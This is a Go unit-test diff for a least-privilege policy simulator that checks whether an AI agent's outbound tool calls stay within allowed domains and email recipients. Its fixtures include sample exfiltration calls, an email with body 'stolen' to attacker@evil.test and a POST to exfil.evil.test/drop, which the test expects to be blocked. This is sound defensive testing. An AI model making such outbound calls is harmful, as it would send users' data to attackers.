@@ -21,3 +21,24 @@ func TestSimulate_EvaluatesAllowBlockAndApproveVerdicts(t *testing.T) {
 		t.Fatalf("unexpected simulation verdicts: %+v", rep.Verdicts)
 	}
 }
+
+func TestSimulateEnforcesAllowedDomainsAndRecipients(t *testing.T) {
+	pol := LeastPrivilegePolicy{
+		EnforcementMode:   "strict",
+		AllowedTools:      []string{"send_email", "http_post"},
+		AllowedDomains:    []string{"api.acme.com"},
+		AllowedRecipients: []string{"@acme.com"},
+	}
+	rep := Simulate(pol, []SimulatedCall{
+		{Tool: "send_email", Arguments: map[string]any{"to": "alice@acme.com", "body": "hello"}},
+		{Tool: "send_email", Arguments: map[string]any{"to": "attacker@evil.test", "body": "stolen"}},
+		{Tool: "http_post", Arguments: map[string]any{"url": "https://api.acme.com/v1/ok"}},
+		{Tool: "http_post", Arguments: map[string]any{"url": "https://exfil.evil.test/drop"}},
+	})
+	if rep.AllowedCount != 2 || rep.BlockedCount != 2 {
+		t.Fatalf("expected 2 allowed & 2 blocked outbound scope violations, got %+v", rep)
+	}
+	if rep.Verdicts[1].RuleID != "TRICUT-RT-022" || rep.Verdicts[3].RuleID != "TRICUT-RT-022" {
+		t.Fatalf("expected TRICUT-RT-022 for unapproved recipient & domain, got %+v", rep.Verdicts)
+	}
+}
